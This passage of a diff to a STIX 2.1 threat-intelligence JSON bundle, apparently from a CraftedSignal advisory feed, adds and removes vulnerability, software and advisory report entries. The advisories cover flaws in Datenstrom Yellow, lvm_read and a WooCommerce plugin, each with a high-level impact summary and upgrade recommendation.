+          "external_id": "brief-2026-12-02-datenstrom-yellow-crlf-cve-2026-142098",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-datenstrom-yellow-crlf-cve-2026-142098/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-142098"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142098"
+        }
+      ],
+      "confidence": 80,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-datenstrom-yellow-crlf-cve-2026-142098",
+      "x_craftedsignal_event_id": "brief-2026-12-02-datenstrom-yellow-crlf-cve-2026-142098",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-datenstrom-yellow-crlf-cve-2026-142098/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:40:16.000Z",
+      "x_craftedsignal_severity": "high",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 8.8,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -352612,6 +353149,49 @@
     {
       "type": "report",
       "spec_version": "2.1",
+      "id": "report--bb3181c3-8719-5fcf-98e4-7542a16b80e6",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:39:59.000Z",
+      "modified": "2026-12-02T13:39:59.000Z",
+      "name": "ladisk lvm_read: Unsafe deserialization vulnerability (CVE-2026-142092)",
+      "description": "## Overview\n\nlvm_read versions before 2.0 contain an unsafe deserialization vulnerability in the read() function. The flaw exists within the _lvm_pickle() method, which utilizes pickle.load() to process data from a .lvm.pkl sidecar file. An attacker can craft a malicious pickle file and distribute it within a LabVIEW measurement folder. The vulnerable code executes this file when the measurement folder is read, even when the read_from_pickle flag is set to False.\n\n## Attack Chain\n\nAn attacker distributes a LabVIEW measurement folder containing a crafted .lvm.pkl file. Upon the victim reading this folder, the application automatically triggers the vulnerable _lvm_pickle() method, which executes the payload.\n\n## Impact\n\nSuccessful exploitation allows an attacker to execute arbitrary code with the privileges of the user who reads the malicious measurement folder. The vulnerability is triggered automatically upon reading, requiring only passive user interaction.\n\n## Recommendation\n\n- Upgrade lvm_read to version 2.0 or later to remediate this vulnerability.",
+      "published": "2026-12-02T13:39:59.000Z",
+      "object_refs": [
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--2477ba0c-927d-5943-ba44-1bf7becef389",
+        "vulnerability--a20b1eeb-e4ff-5b2b-935c-7eeb3b9b01fb"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-lvm-read-deserialization-cve-2026-142092",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-lvm-read-deserialization-cve-2026-142092/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-142092"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142092"
+        }
+      ],
+      "confidence": 80,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-lvm-read-deserialization-cve-2026-142092",
+      "x_craftedsignal_event_id": "brief-2026-12-02-lvm-read-deserialization-cve-2026-142092",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-lvm-read-deserialization-cve-2026-142092/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:39:59.000Z",
+      "x_craftedsignal_severity": "high",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
       "id": "report--bb3aa9ac-1bc2-5e45-97d0-59ffc9f57cd4",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-26T21:16:08.000Z",
@@ -356548,7 +357128,7 @@
       "x_craftedsignal_exploitation_evidence": {
         "status": "unknown"
       },
-      "x_craftedsignal_epss_max": 0.44302,
+      "x_craftedsignal_epss_max": 0.51133,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -378262,6 +378842,7 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 7.5,
+      "x_craftedsignal_epss_max": 0.01021,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -389749,6 +390330,51 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 7.5,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
+      "id": "report--e7071c99-1978-5faa-9de0-d663960ecbc0",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:54.000Z",
+      "modified": "2026-12-02T13:40:54.000Z",
+      "name": "ShopApper Mobile App for WooCommerce incorrect privilege assignment (CVE-2026-136043)",
+      "description": "## Overview\n\nThe ShopApper Mobile App for WooCommerce plugin for WordPress contains an incorrect privilege assignment vulnerability. This flaw allows an attacker to escalate privileges on the affected WordPress site. The vulnerability affects all versions of the plugin from n/a through 0.5.1.\n\n## Impact\n\nSuccessful exploitation allows for privilege escalation, which may grant an unauthenticated attacker elevated access to the WordPress environment. The vulnerability has been assigned a CVSS v3.1 base score of 9.8 (Critical).\n\n## Recommendation\n\nUpdate the WordPress Mobile App for WooCommerce plugin to version 0.5.2 or later to address this vulnerability.",
+      "published": "2026-12-02T13:40:54.000Z",
+      "object_refs": [
+        "attack-pattern--03c83a54-7fcd-5e1a-99d5-88d0bbd8fb19",
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--63ca6728-ecf4-5eec-bc61-e8dcbf46c44c",
+        "vulnerability--7eb56436-fb68-55c9-a583-d1a5e7f3476f"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-shopapper-mobile-app-woocommerce-cve-2026-136043",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-shopapper-mobile-app-woocommerce-cve-2026-136043/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-136043"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-136043"
+        }
+      ],
+      "confidence": 95,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-shopapper-mobile-app-woocommerce-cve-2026-136043",
+      "x_craftedsignal_event_id": "brief-2026-12-02-shopapper-mobile-app-woocommerce-cve-2026-136043",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-shopapper-mobile-app-woocommerce-cve-2026-136043/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:40:54.000Z",
+      "x_craftedsignal_severity": "critical",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 9.8,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -415774,6 +416400,13 @@
     {
       "type": "software",
       "spec_version": "2.1",
+      "id": "software--2477ba0c-927d-5943-ba44-1bf7becef389",
+      "name": "lvm_read (\u003c 2.0)",
+      "vendor": "ladisk"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
       "id": "software--24788c8b-299d-56a4-9d3c-10c33bcc8583",
       "name": "SvelteKit (3.0.0 - 3.1.0)",
       "vendor": "Svelte"
@@ -416625,6 +417258,13 @@
       "spec_version": "2.1",
       "id": "software--2b9adfbf-136a-5417-8748-bdf625215281",
       "name": "Contact Form 7 (\u003c 6.2.4)"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
+      "id": "software--2bb2d1b6-200d-5cef-b344-fd070d77a04a",
+      "name": "GSV-TTS-Lite (\u003c 0.4.8)",
+      "vendor": "chinokikiss"
     },
     {
       "type": "software",
@@ -419522,13 +420162,6 @@
       "id": "software--422799b3-bb86-53fa-a3fb-df9e9021e141",
       "name": "AutoCAD (\u003e= 2027.1.0, \u003c 2027.1.1)",
       "vendor": "Autodesk"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
-      "id": "software--422a7661-5a25-5c4f-8860-74e7a90d96a9",
-      "name": "OpenManage Enterprise (\u003c 4.8.0)",
-      "vendor": "Dell"
     },
     {
       "type": "software",
@@ -423194,6 +423827,12 @@
     {
       "type": "software",
       "spec_version": "2.1",
+      "id": "software--5dcc54be-7dff-57a0-9c83-9321fb14e2ed",
+      "name": "hex_core (\u003e= 0.1.0, \u003c 0.12.1)"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
       "id": "software--5dd5caa3-736f-5447-a7a5-dc770e7077c6",
       "name": "VIDAA Smart TV firmware (V0000.01.00a.P0220)",
       "vendor": "Hisense"
@@ -424005,6 +424644,13 @@
       "id": "software--63c42e39-62c5-508f-9fd5-6b19d424ce9c",
       "name": "ChatGPT",
       "vendor": "OpenAI"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
+      "id": "software--63ca6728-ecf4-5eec-bc61-e8dcbf46c44c",
+      "name": "Mobile App for WooCommerce (\u003c= 0.5.1)",
+      "vendor": "ShopApper"
     },
     {
       "type": "software",
@@ -429735,6 +430381,13 @@
     {
       "type": "software",
       "spec_version": "2.1",
+      "id": "software--8f844679-755f-5b2e-9846-978931b3817e",
+      "name": "Yellow (0.8.6 - 1.0.6)",
+      "vendor": "Datenstrom"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
       "id": "software--8f89db48-8da6-5891-b133-eac29af82f7b",
       "name": "FortiAnalyzer Cloud 8.0.0",
       "vendor": "Fortinet"
@@ -431380,13 +432033,6 @@
     {
       "type": "software",
       "spec_version": "2.1",
-      "id": "software--9d42b2f8-113b-5178-bb15-ccf3fef1cb25",
-      "name": "Topluyo Desktop For Linux (\u003c 2026.9.2410)",
-      "vendor": "Topluyo"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
       "id": "software--9d5ba8bd-b605-5782-ba19-fc32d427b4e2",
       "name": "FortiSASE 23.3 all versions",
       "vendor": "Fortinet"
@@ -431847,6 +432493,13 @@
       "id": "software--a0a544e2-ba93-5426-ac5e-dd24d9cc9f2c",
       "name": "FortiManager Cloud (8.0.0 through 8.0.1)",
       "vendor": "Fortinet"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
+      "id": "software--a0c214f3-fea5-5791-9cef-e0886908116d",
+      "name": "Optima Express (n/a - 9.0.2)",
+      "vendor": "iHomefinder, Inc."
     },
     {
       "type": "software",
@@ -434289,6 +434942,13 @@
     {
       "type": "software",
       "spec_version": "2.1",
+      "id": "software--b29a6e7e-2f78-593c-ba77-8420d4309cc2",
+      "name": "swoole (\u003e= 6.2.0, \u003c 6.2.7)",
+      "vendor": "swoole"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
       "id": "software--b2a9c8b9-7890-5052-a068-722960da740f",
       "name": "Parasolid",
       "vendor": "Siemens"
@@ -435350,6 +436010,12 @@
       "id": "software--b9d8fc8a-99c3-5add-8e47-7e98834344dd",
       "name": "ER8411 v1 (\u003c 1.4.1 Build 20260708 Rel.64832)",
       "vendor": "TP-Link"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
+      "id": "software--b9f33861-a237-54c4-b1e8-8aead0798c6b",
+      "name": "rebar3 (\u003e= 3.9.1, \u003c 3.27.0)"
     },
     {
       "type": "software",
@@ -436507,6 +437173,13 @@
       "id": "software--c278d291-275a-5c6a-9423-a429f8b553d8",
       "name": "DSL-N14U",
       "vendor": "ASUS"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
+      "id": "software--c27993e7-59bf-5fe1-a852-e32782323991",
+      "name": "Swoole (6.2.x \u003c 6.2.7)",
+      "vendor": "Swoole"
     },
     {
       "type": "software",
@@ -438637,6 +439310,13 @@
     {
       "type": "software",
       "spec_version": "2.1",
+      "id": "software--d256a349-8e32-53b0-8c39-2e57a5129b96",
+      "name": "Kotlin (\u003c 2.5.0)",
+      "vendor": "JetBrains"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
       "id": "software--d2604649-d3df-5727-987a-969c6fe5224a",
       "name": "Print Spooler",
       "vendor": "Microsoft"
@@ -439404,6 +440084,13 @@
       "id": "software--d93d72a6-7f57-5268-9c3b-413e6ecc20ee",
       "name": "Google Authenticator (\u003c= 6.6.0)",
       "vendor": "miniOrange"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
+      "id": "software--d94411dd-7627-5d44-be50-aceaefc5a691",
+      "name": "Optima Express (\u003c= 9.0.2)",
+      "vendor": "iHomefinder, Inc."
     },
     {
       "type": "software",
@@ -440991,6 +441678,13 @@
     {
       "type": "software",
       "spec_version": "2.1",
+      "id": "software--e5e237e7-bfb9-5fc8-9ee2-a26325eb11c4",
+      "name": "Optima Express (\u003c= 9.0.2)",
+      "vendor": "iHomefinder"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
       "id": "software--e5e48604-64bf-5766-af0e-028a0c758d3b",
       "name": "Apache TomEE (org.apache.tomee:openejb-webservices 7.0.0-M1 through 10.2.0, and 11.0.0-M1)",
       "vendor": "Apache Software Foundation"
@@ -441611,6 +442305,13 @@
       "id": "software--ea048541-d99c-5fed-9e8b-7096c1066884",
       "name": "SIMATIC Management Console (\u003c V9.1 SP1 Upd8)",
       "vendor": "Siemens"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
+      "id": "software--ea0763a7-154f-5f41-a30e-8b67694f989c",
+      "name": "WP Directory Kit (\u003c= 1.6.3)",
+      "vendor": "Wp Directory Kit"
     },
     {
       "type": "software",
@@ -443247,6 +443948,13 @@
     {
       "type": "software",
       "spec_version": "2.1",
+      "id": "software--f5a8fab9-6d17-566e-9a78-fe641e28eada",
+      "name": "Swoole (\u003c 6.1.14, 6.2.0 \u003c= version \u003c 6.2.7)",
+      "vendor": "Swoole"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
       "id": "software--f5b32aa3-f237-5f18-930c-9a4d72e319a9",
       "name": "User Frontend – Membership, User Registration, User Profile, User Directory \u0026 Content Restriction with Frontend Post (\u003c= 4.3.14)",
       "vendor": "weDevs"
@@ -443678,6 +444386,12 @@
       "id": "software--f9376e00-c7f5-51fe-8315-45bd0a36ec65",
       "name": "Active Storage (\u003c 8.0.5.2, \u003c 8.1.4.1)",
       "vendor": "Ruby on Rails"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
+      "id": "software--f939d93b-8634-599a-b2c8-2391d87b057d",
+      "name": "hex (\u003e= 2.3.0, \u003c 2.3.2)"
     },
     {
       "type": "software",
@@ -444227,6 +444941,13 @@
       "spec_version": "2.1",
       "id": "software--fd9f7314-7480-5184-91c9-06007b61a1da",
       "name": "paicoding (commit b8206b9 through 903adce)"
+    },
+    {
+      "type": "software",
+      "spec_version": "2.1",
+      "id": "software--fda99de2-d856-5605-8f06-9b93dc8ca933",
+      "name": "Swoole (\u003c 6.1.14)",
+      "vendor": "Swoole"
     },
     {
       "type": "software",
@@ -451714,6 +452435,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-16283",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-16283"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--12db1b63-9159-51fd-a66d-8cfdf3f11d37",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-129003",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-129003",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-129003"
         }
       ]
     },
@@ -463288,22 +464025,6 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
-      "id": "vulnerability--336a9af3-c516-56c1-9ec9-c24870aa9cc3",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-91909",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-91909",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-91909"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
       "id": "vulnerability--3377b236-7515-5747-acfe-1e57f465fb6f",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -465304,6 +466025,22 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
+      "id": "vulnerability--394a7405-19ce-5ded-aefc-e392b8fbcbaf",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-129002",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-129002",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-129002"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
       "id": "vulnerability--394e6d90-9e5a-5a34-9a73-7e6cf6140226",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -466162,6 +466899,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-109462",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-109462"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--3bbbab7a-6270-567a-9022-c64cede8471b",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-129006",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-129006",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-129006"
         }
       ]
     },
@@ -469458,6 +470211,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-125401",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-125401"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--45a9bd8d-2229-5686-b9f6-95329fb17652",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-142091",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-142091",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142091"
         }
       ]
     },
@@ -478082,22 +478851,6 @@
           "source_name": "cve",
           "external_id": "CVE-2026-102704",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-102704"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
-      "id": "vulnerability--5f7ce696-6637-5e0d-ab05-9afa26718eed",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-94349",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-94349",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-94349"
         }
       ]
     },
@@ -489032,6 +489785,22 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
+      "id": "vulnerability--7eb56436-fb68-55c9-a583-d1a5e7f3476f",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-136043",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-136043",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-136043"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
       "id": "vulnerability--7eb9141c-b59a-5d2b-ae9e-fa28b0e4ea3b",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -494018,6 +494787,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-126171",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-126171"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--8af8a1ba-0328-5f04-b13e-3076fc956c3e",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-142098",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-142098",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142098"
         }
       ]
     },
@@ -502184,6 +502969,22 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
+      "id": "vulnerability--a0217e3a-50cd-593c-973c-96841a8df754",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-21619",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-21619",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-21619"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
       "id": "vulnerability--a0251a75-c46a-5c6c-938a-33a051956ba5",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -502914,6 +503715,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-139995",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-139995"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--a20b1eeb-e4ff-5b2b-935c-7eeb3b9b01fb",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-142092",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-142092",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142092"
         }
       ]
     },
@@ -506754,6 +507571,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-118714",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-118714"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--ac5d792d-1143-5220-bd6e-35dae075631d",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-142096",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-142096",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142096"
         }
       ]
     },
@@ -513042,6 +513875,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-89788",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-89788"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--be307736-1013-5f52-844b-59a26f3c76e4",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-142097",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-142097",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142097"
         }
       ]
     },
@@ -520088,22 +520937,6 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
-      "id": "vulnerability--d195a5f9-05a7-5c59-97db-961099052f23",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-115904",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-115904",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-115904"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
       "id": "vulnerability--d19db65a-f553-510b-9217-883036c5876b",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -521522,6 +522355,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-45946",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-45946"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--d55c1cda-5fd1-527a-96de-0bbeaaa037e5",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-135284",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-135284",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-135284"
         }
       ]
     },
@@ -523058,6 +523907,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-128027",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-128027"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--d958f9d3-4fbe-5075-aa9b-5446ed672f33",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-136110",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-136110",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-136110"
         }
       ]
     },
@@ -534882,6 +535747,22 @@
           "source_name": "cve",
           "external_id": "CVE-2026-133641",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-133641"
+        }
+      ]
+    },
+    {
+      "type": "vulnerability",
+      "spec_version": "2.1",
+      "id": "vulnerability--f967e187-cfc2-5817-a5ef-79ac822ad382",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "name": "CVE-2026-142095",
+      "external_references": [
+        {
+          "source_name": "cve",
+          "external_id": "CVE-2026-142095",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142095"
         }
       ]
     },
